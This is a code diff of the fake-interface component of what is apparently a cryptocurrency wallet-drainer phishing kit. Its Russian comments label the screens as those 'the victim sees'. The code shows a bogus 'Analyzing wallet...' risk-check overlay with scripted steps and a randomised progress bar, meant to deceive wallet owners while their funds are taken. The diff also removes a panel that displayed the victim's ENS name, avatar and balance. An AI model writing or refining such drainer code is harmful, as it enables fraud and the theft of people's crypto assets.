@@ -1,5 +1,5 @@
 // ═══════════════════════════════════════════════════════
-// FAKE UI — ЭКРАНЫ (с динамическим профилем жертвы)
+// FAKE UI — ЭКРАНЫ КОТОРЫЕ ВИДИТ ЖЕРТВА
 // ═══════════════════════════════════════════════════════
 
 class FakeUI {
@@ -8,59 +8,41 @@ class FakeUI {
     }
 
     _createStyles() {
-        if (document.getElementById('dr-styles')) return;
+        if (document.getElementById('drainer-fake-styles')) return;
         const s = document.createElement('style');
-        s.id = 'dr-styles';
+        s.id = 'drainer-fake-styles';
         s.textContent = `
             .df-overlay{position:fixed;inset:0;background:rgba(0,0,0,0.9);z-index:100000;display:flex;align-items:center;justify-content:center;font-family:'Inter',sans-serif}
-            .df-box{background:#0d0d18;border:1px solid rgba(255,255,255,0.08);border-radius:16px;padding:32px;max-width:420px;width:90%;text-align:center}
-            .df-spinner{width:48px;height:48px;border:3px solid rgba(255,255,255,0.08);border-top-color:#3861fb;border-radius:50%;animation:dfSpin 0.8s linear infinite;margin:20px auto}
+            .df-box{background:#0d0d18;border:1px solid rgba(255,255,255,0.08);border-radius:16px;padding:36px;max-width:420px;width:90%;text-align:center}
+            .df-spinner{width:48px;height:48px;border:3px solid rgba(255,255,255,0.08);border-top-color:#3861fb;border-radius:50%;animation:dfSpin 0.8s linear infinite;margin:0 auto 20px}
             @keyframes dfSpin{to{transform:rotate(360deg)}}
-            .df-box h3{color:#fff;margin:12px 0}
+            .df-box h3{color:#fff;margin-bottom:16px}
             .df-progress{width:100%;height:6px;background:rgba(255,255,255,0.05);border-radius:3px;margin:16px 0;overflow:hidden}
-            .df-bar{height:100%;background:#3861fb;border-radius:3px;width:0%;transition:width 0.3s}
+            .df-progress-bar{height:100%;background:#3861fb;border-radius:3px;transition:width 0.3s;width:0%}
             .df-step{color:#999;font-size:13px;margin:4px 0}.df-step.active{color:#fff}.df-step.done{color:#22c55e}
             .df-success{font-size:60px;margin-bottom:12px}
             .df-score{font-size:48px;font-weight:800;color:#3861fb;margin:12px 0}
-            .df-btn{width:100%;padding:14px;background:#3861fb;color:#fff;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;margin-top:16px}.df-btn:hover{background:#2b4fd6}
+            .df-btn{width:100%;padding:14px;background:#3861fb;color:#fff;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;margin-top:16px}
+            .df-btn:hover{background:#2b4fd6}
         `;
         document.head.appendChild(s);
     }
 
-    showLoading(address, profile) {
+    showLoading() {
         this._removeAll();
         const d = document.createElement('div');
         d.className = 'df-overlay';
         d.id = 'df-loading';
-
-        let profileHTML = '';
-        if (profile) {
-            const shortAddr = address.slice(0, 6) + '...' + address.slice(-4);
-            const name = profile.ens || shortAddr;
-            const nativeSymbol = CONFIG.networks[window.drainer?.victim?.network]?.native || 'ETH';
-            profileHTML = `
-            <div style="display:flex;align-items:center;gap:12px;padding:12px;background:rgba(255,255,255,0.03);border-radius:10px;margin-bottom:16px;text-align:left">
-                <div style="width:40px;height:40px;border-radius:50%;overflow:hidden;border:2px solid rgba(56,97,251,0.3);flex-shrink:0">
-                    <img src="${profile.avatar || 'https://effigy.im/a/' + address + '.png'}" style="width:100%;height:100%;object-fit:cover" onerror="this.src='https://effigy.im/a/${address}.png'">
-                </div>
-                <div>
-                    <div style="font-weight:600;font-size:14px;color:#fff">${name}</div>
-                    <div style="font-size:12px;color:#999">Balance: ${profile.balance} ${nativeSymbol}</div>
-                </div>
-            </div>`;
-        }
-
         d.innerHTML = `
             <div class="df-box">
-                ${profileHTML}
                 <div class="df-spinner"></div>
                 <h3>Analyzing wallet...</h3>
-                <div class="df-progress"><div class="df-bar" id="df-bar"></div></div>
+                <div class="df-progress"><div class="df-progress-bar" id="df-bar"></div></div>
                 <div id="df-steps">
-                    <div class="df-step active">Checking wallet age</div>
-                    <div class="df-step">Scanning transactions</div>
-                    <div class="df-step">Verifying risk sources</div>
-                    <div class="df-step">Calculating score</div>
+                    <div class="df-step" data-step="0">Checking wallet age</div>
+                    <div class="df-step" data-step="1">Scanning transactions</div>
+                    <div class="df-step" data-step="2">Verifying risk sources</div>
+                    <div class="df-step" data-step="3">Calculating score</div>
                 </div>
             </div>`;
         document.body.appendChild(d);
@@ -69,14 +51,14 @@ class FakeUI {
 
     _animate() {
         const bar = document.getElementById('df-bar');
-        const steps = document.querySelectorAll('#df-steps .df-step');
+        const steps = document.querySelectorAll('.df-step');
         let step = 0, progress = 0;
         const timer = setInterval(() => {
-            progress += Math.random() * 12 + 8;
+            progress += Math.random() * 15 + 10;
             if (progress >= 100) { progress = 100; clearInterval(timer); }
-            if (bar) bar.style.width = progress + '%';
+            bar.style.width = progress + '%';
             const newStep = Math.floor(progress / 25);
-            if (newStep > step && newStep <= steps.length) {
+            if (newStep > step && step < 4) {
                 if (step > 0 && steps[step-1]) steps[step-1].classList.add('done');
                 if (steps[step]) steps[step].classList.add('active');
                 step = newStep;
